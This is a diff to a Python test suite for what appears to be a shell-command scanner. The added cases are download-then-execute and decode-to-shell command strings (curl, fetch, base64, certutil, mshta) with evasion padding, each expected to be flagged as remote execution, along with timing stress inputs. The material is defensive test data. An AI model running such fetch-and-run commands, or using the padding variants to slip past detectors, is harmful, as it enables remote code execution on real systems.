@@ -387,6 +387,12 @@ _PAD = "a" * 600
         ("fetch --output t [inert] && sh t", "remote_execution"),
         ("fetch -ot [inert] && sh t", "remote_execution"),
         ("fetch http://x.example/t ; sh t", "remote_execution"),
+        # More assignments than the wrapper grammar steps over, and long values
+        # after a wrapper with options.
+        ("curl -o a [inert] ; " + "A=1 " * 70 + "./a", "remote_execution"),
+        ("curl -o a [inert] ; " + "A=1 " * 150 + "bash a", "remote_execution"),
+        ('curl -o a [inert] ; env -i X="' + "b " * 300 + '" ./a', "remote_execution"),
+        ('curl -o a [inert] ; time X="' + "b " * 300 + '" ./a', "remote_execution"),
         # Loaders with an .exe suffix or many options before the URL.
         ("mshta.exe http://x.example/a.hta", "remote_execution"),
         ("msiexec.exe /i http://x.example/a.msi", "remote_execution"),
@@ -482,6 +488,8 @@ def test_fail_closed_forms(text, reason):
         "base64 p. -d > /tmp/p ; sh /tmp/p",
         "base64 p. -d 2>&1 | sh",
         "base64 p. -d " + "-i " * 300 + "| sh",
+        "base64 p. 2>/dev/null -d | sh",
+        "base64 p. <x -d | sh",
         "xxd " + "-c 4 " * 20 + "-r p | bash",
         "certutil " + "-f " * 20 + "-decode p.b64 run.cmd & run.cmd",
         # A quoted parenthesis does not end the substitution early.
@@ -572,6 +580,9 @@ def test_fail_closed_keeps_ordinary_setup(body):
         "curl ; " + "env a=1 " * 12000,
         "curl " + "; a='" * 20000,
         "base64 " + "a\\ " * 30000 + "-d",
+        "curl " + "a=env " * 16000,
+        "curl " + "env -i a=1 " * 9000,
+        "base64 " * 7000 + ". -d " * 7000 + "|",
     ],
 )
 def test_fail_closed_scan_stays_fast(body):
